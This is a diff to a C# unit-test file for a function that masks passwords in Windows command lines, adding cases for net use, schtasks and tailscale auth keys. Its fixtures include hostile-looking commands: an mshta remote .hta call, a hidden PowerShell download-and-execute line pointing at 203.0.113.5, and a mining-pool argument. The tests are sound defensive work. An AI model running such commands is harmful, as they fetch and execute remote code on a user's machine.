@@ -167,6 +167,11 @@ namespace PcCheck.Tests
         [InlineData("curl -H \"Authorization: Bearer Secret77Secret77\"")]
         [InlineData("net user Мария Secret77 /add")]
         [InlineData(@"net use X: \\server\share Secret77 /user:Мария")]
+        [InlineData(@"net use \\203.0.113.5\c$ /user:admin Secret77")]
+        [InlineData(@"net use X: \\server\share /user:""DOM\Мария П"" Secret77 /persistent:yes")]
+        [InlineData("schtasks /create /tn a /tr b.exe /ru admin /rp Secret77 /f")]
+        [InlineData("tailscale up --authkey Secret77")]
+        [InlineData("tailscale up --auth-key=Secret77")]
         public void Usual_ways_to_write_a_password_are_known(string command) =>
             Assert.DoesNotContain("Secret77", Secrets.Hide(command));
 
@@ -175,6 +180,9 @@ namespace PcCheck.Tests
         [InlineData("/c mshta https://a.example/x.hta")]
         [InlineData("-w hidden -c iwr http://203.0.113.5:8080/a.ps1 | iex")]
         [InlineData("net user")]
+        [InlineData(@"net use X: \\server\share /user:Мария /persistent:yes")]
+        [InlineData(@"net use X: \\server\share /user:Мария *")]
+        [InlineData("runas /user:Мария cmd.exe")]
         [InlineData("server.exe -port 8080 -path C:\\a -pid 12")]
         [InlineData("-o stratum+tcp://pool.example:3333")]
         public void Command_without_a_password_stays_as_it_is(string command) => Assert.Equal(command, Secrets.Hide(command));
@@ -183,7 +191,7 @@ namespace PcCheck.Tests
         public void Endless_command_does_not_hold_up_the_watch()
         {
             var clock = System.Diagnostics.Stopwatch.StartNew();
-            foreach (string part in new[] { "pass", "net use ", "\\", "net use \\\\a", "securestring -a", "'", "a:", "://a", "7z " })
+            foreach (string part in new[] { "pass", "net use ", "\\", "net use \\\\a", "net use /user:a ", "/rp ", "securestring -a", "'", "a:", "://a", "7z " })
                 Assert.True(Secrets.Hide(string.Concat(Enumerable.Repeat(part, 32000 / part.Length))).Length <= 5000);
             Assert.True(clock.Elapsed < TimeSpan.FromSeconds(20), "Заняло " + clock.Elapsed);
         }
